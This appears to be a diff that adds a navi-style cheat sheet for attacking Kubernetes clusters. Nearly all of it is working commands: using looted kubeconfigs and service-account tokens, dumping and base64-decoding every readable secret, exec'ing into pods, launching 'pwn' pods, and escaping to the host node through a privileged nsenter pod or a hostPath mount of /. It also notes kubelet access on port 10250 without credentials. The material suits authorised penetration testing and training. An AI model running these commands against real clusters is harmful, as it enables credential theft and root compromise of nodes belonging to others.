@@ -1,0 +1,68 @@
+% cloud, kubernetes, k8s
+@ vars-common
+
+; Kubernetes attack/enum. kubectl is installed. From inside a pod the service
+; account token is at /var/run/secrets/kubernetes.io/serviceaccount/.
+; kubeletctl (github.com/cyberark/kubeletctl) and peirates are not installed.
+
+$ ns: echo 'default kube-system' | tr ' ' '\n'
+
+; ---- Use a found kubeconfig / token ----
+
+# point kubectl at a looted kubeconfig
+kubectl --kubeconfig ./kubeconfig get pods -A
+
+# use a service-account token + API server directly
+kubectl --server https://<ip>:6443 --token "$(cat token)" --insecure-skip-tls-verify get pods
+
+; ---- From inside a pod (token auto-mounted) ----
+
+# what am I allowed to do? (the single most useful command)
+kubectl auth can-i --list
+
+# can I create pods? (pod-create often = node compromise)
+kubectl auth can-i create pods
+# can I read secrets cluster-wide?
+kubectl auth can-i get secrets -A
+
+; ---- Enumerate ----
+
+# namespaces, pods, nodes
+kubectl get ns; kubectl get pods -A -o wide; kubectl get nodes -o wide
+
+# dump all secrets you can read (tokens, creds, certs)
+kubectl get secrets -A -o json | jq -r '.items[]|.metadata.name,(.data|to_entries[]|.key+": "+(.value|@base64d))'
+
+# describe a pod (env vars, mounts, images often leak creds)
+kubectl describe pod <pod> -n <ns>
+
+# roles / bindings (find over-privileged accounts)
+kubectl get clusterrolebindings -o wide; kubectl get rolebindings -A
+
+; ---- Execute / shell ----
+
+# exec into a running pod
+kubectl exec -it <pod> -n <ns> -- /bin/sh
+
+# run a throwaway pod
+kubectl run pwn --image=alpine --restart=Never -it -- sh
+
+; ---- Node/host escape (if you can create privileged pods) ----
+
+# mount the host filesystem into a privileged pod -> chroot = root on the node
+kubectl run pwn --image=alpine --restart=Never --overrides='{"spec":{"hostPID":true,"containers":[{"name":"p","image":"alpine","command":["nsenter","--mount=/proc/1/ns/mnt","--","/bin/sh"],"securityContext":{"privileged":true},"stdin":true,"tty":true}]}}' -it
+
+# simpler: a pod that mounts hostPath / (then chroot /host)
+kubectl apply -f - <<'YAML'
+apiVersion: v1
+kind: Pod
+metadata: {name: pwn}
+spec:
+  containers:
+  - {name: p, image: alpine, command: ["sleep","1d"], volumeMounts: [{name: h, mountPath: /host}]}
+  volumes:
+  - {name: h, hostPath: {path: /}}
+YAML
+
+; ---- kubelet (10250) without creds ----
+; kubeletctl -i --server <node> pods   /   exec "<cmd>" -p <pod> -c <container>
